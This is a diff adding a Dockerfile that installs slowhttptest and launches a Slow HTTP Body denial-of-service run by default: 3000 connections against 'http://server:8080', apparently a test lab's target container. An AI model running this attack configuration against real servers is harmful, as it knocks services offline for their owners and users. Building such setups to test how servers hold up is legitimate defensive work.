@@ -1,0 +1,13 @@
+FROM ubuntu:20.04
+
+# Avoid interactive prompts during package installation
+ENV DEBIAN_FRONTEND=noninteractive
+
+# Install slowhttptest and clean up
+RUN apt-get update && \
+    apt-get install -y slowhttptest curl && \
+    apt-get clean && \
+    rm -rf /var/lib/apt/lists/*
+
+# Default command to perform Slow HTTP Body attack
+CMD ["slowhttptest", "-c", "3000", "-B", "-g", "-o", "my_body_stats", "-i", "110", "-r", "200", "-s", "8192", "-t", "FAKEVERB", "-u", "http://server:8080", "-x", "10", "-p", "3"]
